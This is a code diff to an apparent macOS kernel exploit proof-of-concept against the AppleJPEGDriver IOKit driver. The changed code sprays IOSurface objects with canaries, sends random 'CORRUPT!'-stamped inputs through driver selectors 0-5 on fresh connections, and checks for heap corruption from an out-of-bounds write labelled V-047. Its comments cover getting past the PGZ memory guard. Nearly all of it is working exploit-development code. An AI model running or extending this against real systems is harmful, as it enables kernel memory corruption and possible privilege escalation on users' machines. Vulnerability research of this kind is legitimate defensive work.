@@ -140,78 +140,57 @@ int main() {
      * Use fully random input with capped resize to avoid
      * NULL deref. Check canaries after EVERY attempt.
      * -------------------------------------------------------- */
-    logmsg("[Phase 4] Triggering V-047 OOB (PGZ should be exhausted)...\n");
-
-    io_service_t svc = IOServiceGetMatchingService(
-        kIOMasterPortDefault, IOServiceMatching("AppleJPEGDriver"));
-    if (!svc) { logmsg("[FAIL] AppleJPEGDriver not found\n"); return 1; }
-
-    io_connect_t conn;
-    kern_return_t kr = IOServiceOpen(svc, mach_task_self(), 0, &conn);
-    IOObjectRelease(svc);
-    if (kr != KERN_SUCCESS) {
-        logmsg("[FAIL] IOServiceOpen: 0x%08x\n", kr);
-        return 1;
-    }
-    logmsg("[+] AppleJPEGDriver opened\n");
-
-    /* Initialize both decoder and encoder — the random fuzzer that
-     * triggered OOB called sel 0-3 before reaching sel 4/5.
-     * The Ext selectors may require prior initialization. */
-    uint8_t dummy[4096] = {0};
-    size_t dummysz = sizeof(dummy);
-    kr = IOConnectCallStructMethod(conn, 0, NULL, 0, dummy, &dummysz);
-    logmsg("  initDecoder (sel 0): 0x%08x\n", kr);
-    dummysz = sizeof(dummy);
-    kr = IOConnectCallStructMethod(conn, 2, NULL, 0, dummy, &dummysz);
-    logmsg("  initEncoder (sel 2): 0x%08x\n", kr);
+    logmsg("[Phase 4] Triggering V-047 OOB with fresh connections...\n");
+    logmsg("  Each iteration: open → sel 0-5 (all sizes) → close\n");
+    logmsg("  Check canaries between iterations\n");
+    logmsg("  PGZ samples probabilistically — some iters won't be guarded\n\n");
 
     uint8_t input[4096];
     uint8_t output[4096];
     int corruption_found = 0;
-
-    /* Replicate the EXACT fuzzer pattern that produced OOB:
-     * iterate selectors 0-20, sizes 4..4096, random data.
-     * The original fuzzer hit OOB at sel=5 sz=4096 after ~59 attempts.
-     * Most calls return errors harmlessly. The OOB happens when a
-     * specific random combination passes validation on sel 4 or 5. */
     size_t sizes[] = {4, 8, 16, 32, 64, 128, 256, 512, 1024, 4096};
     int nsizes = sizeof(sizes) / sizeof(sizes[0]);
-    int attempt = 0;
 
-    for (int iter = 0; iter < 10 && !corruption_found; iter++) {
-        for (int sel = 0; sel <= 20 && !corruption_found; sel++) {
-            for (int si = 0; si < nsizes && !corruption_found; si++) {
+    for (int iter = 0; iter < 50 && !corruption_found; iter++) {
+        /* Fresh connection each iteration */
+        io_service_t svc = IOServiceGetMatchingService(
+            kIOMasterPortDefault, IOServiceMatching("AppleJPEGDriver"));
+        if (!svc) { logmsg("[FAIL] service not found\n"); break; }
+
+        io_connect_t conn;
+        kern_return_t kr = IOServiceOpen(svc, mach_task_self(), 0, &conn);
+        IOObjectRelease(svc);
+        if (kr != KERN_SUCCESS) { logmsg("[FAIL] open: 0x%x\n", kr); break; }
+
+        /* Run sel 0 through 5, all sizes — matching original fuzzer */
+        for (int sel = 0; sel <= 5; sel++) {
+            for (int si = 0; si < nsizes; si++) {
                 size_t sz = sizes[si];
                 arc4random_buf(input, sz);
 
-                /* Stamp CORRUPT! in data if large enough */
                 if (sz >= 0x90) {
                     for (int j = 0x84; j < (int)sz - 7; j += 8)
                         memcpy(input + j, "CORRUPT!", 8);
                 }
 
-                /* Log every attempt */
-                {
-                    char line[256];
-                    int len = snprintf(line, sizeof(line),
-                        "attempt=%d sel=%d sz=%zu\n", attempt, sel, sz);
-                    if (logfd >= 0) { write(logfd, line, len); fcntl(logfd, F_FULLFSYNC); }
-                }
-
                 size_t outsz = sizeof(output);
                 kr = IOConnectCallStructMethod(conn, sel, input, sz,
                                                output, &outsz);
-                attempt++;
-
-                if (attempt % 100 == 0)
-                    logmsg("  attempt %d (iter=%d sel=%d sz=%zu): 0x%08x\n",
-                           attempt, iter, sel, sz, kr);
             }
         }
-        logmsg("[*] Iteration %d complete (%d attempts)\n", iter, attempt);
 
-        /* Check canaries after each full iteration */
+        IOServiceClose(conn);
+
+        {
+            char line[64];
+            int len = snprintf(line, sizeof(line), "iter=%d complete\n", iter);
+            if (logfd >= 0) { write(logfd, line, len); fcntl(logfd, F_FULLFSYNC); }
+        }
+
+        if (iter % 10 == 0)
+            logmsg("  iter %d: sel 0-5 complete, checking canaries...\n", iter);
+
+        /* Check canaries after each iteration */
         for (int i = 1; i < SPRAY_COUNT; i += 2) {
             NSString *key = [NSString stringWithFormat:@"canary_%d", i];
             CFTypeRef val = IOSurfaceCopyValue(target, (__bridge CFStringRef)key);
@@ -227,7 +206,7 @@ int main() {
                     if (magic != 0xDEADBEEF) {
                         logmsg("\n!!! CORRUPTION DETECTED !!!\n");
                         logmsg("  Canary %d: magic=0x%08x (expected 0xDEADBEEF)\n", i, magic);
-                        logmsg("  Attempt: %d\n", attempt);
+                        logmsg("  Iteration: %d\n", iter);
                         logmsg("  First 64 bytes: ");
                         for (int b = 0; b < 64 && b < len; b++)
                             logmsg("%02x", bytes[b]);
@@ -255,7 +234,7 @@ int main() {
                             logmsg("\n!!! CANARY BYTE CORRUPTION at offset %d !!!\n", b);
                             logmsg("  Canary %d: byte[%d]=0x%02x (expected 0x%02x)\n",
                                    i, b, bytes[b], CANARY_BYTE);
-                            logmsg("  Attempt: %d\n", attempt);
+                            logmsg("  Iteration: %d\n", iter);
                             logmsg("  Context: ");
                             int start = b - 8 > 8 ? b - 8 : 8;
                             int end = b + 16 < len ? b + 16 : (int)len;
@@ -285,11 +264,10 @@ int main() {
     } /* end iter loop */
 
     if (!corruption_found) {
-        logmsg("\n[*] %d attempts across 10 iterations, no corruption detected.\n", attempt);
-        logmsg("[*] PGZ may still be active or OOB landed in non-canary slots.\n");
+        logmsg("\n[*] 50 iterations complete, no corruption detected.\n");
+        logmsg("[*] PGZ may still be sampling all allocations in this zone.\n");
     }
 
-    IOServiceClose(conn);
     for (int s = 0; s < NUM_SURFACES; s++)
         if (surfaces[s]) CFRelease(surfaces[s]);
     close(logfd);
